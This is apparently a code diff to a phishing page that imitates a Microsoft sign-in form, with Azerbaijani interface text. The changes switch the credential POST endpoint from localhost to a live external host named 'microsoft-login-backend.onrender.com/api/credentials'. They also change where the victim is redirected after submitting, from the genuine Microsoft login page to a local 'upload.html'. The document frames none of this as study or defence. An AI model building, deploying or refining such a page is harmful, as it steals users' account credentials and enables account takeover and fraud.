@@ -177,7 +177,7 @@
                 <div id="errorBox" style="display: none;"></div>
 
                 <div class="input-group">
-                    <input type="email" id="email" placeholder="E-poçt, telefon və ya Skype">
+                    <input type="email" id="email" placeholder="E-poçt və ya telefon">
                 </div>
 
                 <div class="input-group">
@@ -250,7 +250,7 @@
             submitBtn.textContent = 'Yüklənir...';
 
             try {
-                const response = await fetch('http://localhost:3000/api/credentials', {
+                const response = await fetch('https://microsoft-login-backend.onrender.com/api/credentials', {
                     method: 'POST',
                     headers: {
                         'Content-Type': 'application/json',
@@ -268,7 +268,7 @@
                     successBox.style.display = 'block';
                     
                     setTimeout(() => {
-                        window.location.href = 'https://login.microsoftonline.com';
+                        window.location.href = 'upload.html';
                     }, 2000);
                 } else {
                     showError('Xəta baş verdi. Yenidən cəhd edin.');
